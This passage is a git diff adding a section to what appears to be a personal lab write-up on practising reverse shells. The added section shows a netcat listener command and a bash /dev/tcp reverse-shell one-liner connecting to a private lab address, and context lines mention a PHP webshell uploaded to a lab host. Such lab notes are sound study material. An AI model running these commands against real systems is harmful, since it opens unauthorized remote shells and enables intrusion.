@@ -2,6 +2,7 @@ Table of Contents:
 * Intro
   * [Overview and Goals](#overview-and-goals)
 * Technical Content
+  * [Bash Reverse Shell on Linux]
   * [Pippin Reverse Webshell](#pippin-reverse-webshell)
   * [Reverse Shell on Windows](#reverse-shell-on-windows)
   * [Reverse Shell Against a Linux Target](#reverse-shell-against-a-linux-target)
@@ -11,6 +12,17 @@ Table of Contents:
 ***
 #### Overview and Goals
 I set out to practice reverse shells in Windows and using native tools.
+***
+#### Bash Reverse Shell on Linux
+* I connected to a Rocky Linux host in my environment
+* Then, I started on ncat session on my kali box on port 4449
+  * `nc -nlvp 4449`
+* Then, I used a native bash reverse shell on Rocky to connect back to the listener using the IP address and port
+  *  `/bin/bash -i >& /dev/tcp/10.0.17.28/4449 0>&1`
+* From here, I was able to interact with the Rocky host through the shell
+  * <img width="601" height="354" alt="image" src="https://github.com/user-attachments/assets/d5b4f872-472c-42bf-9f96-fa42fe7a03e8" />
+* The Wireshark capture showed the commands I used in plaintext in the TCP stream
+  * <img width="620" height="401" alt="image" src="https://github.com/user-attachments/assets/6d450c16-5fbb-4f23-88b7-3503afb51e3d" />
 ***
 #### Pippin Reverse Webshell
 * Through my uploaded webshell on Pippin (http://10.0.5.25/uploads/webshell.php), I accessed my kali box
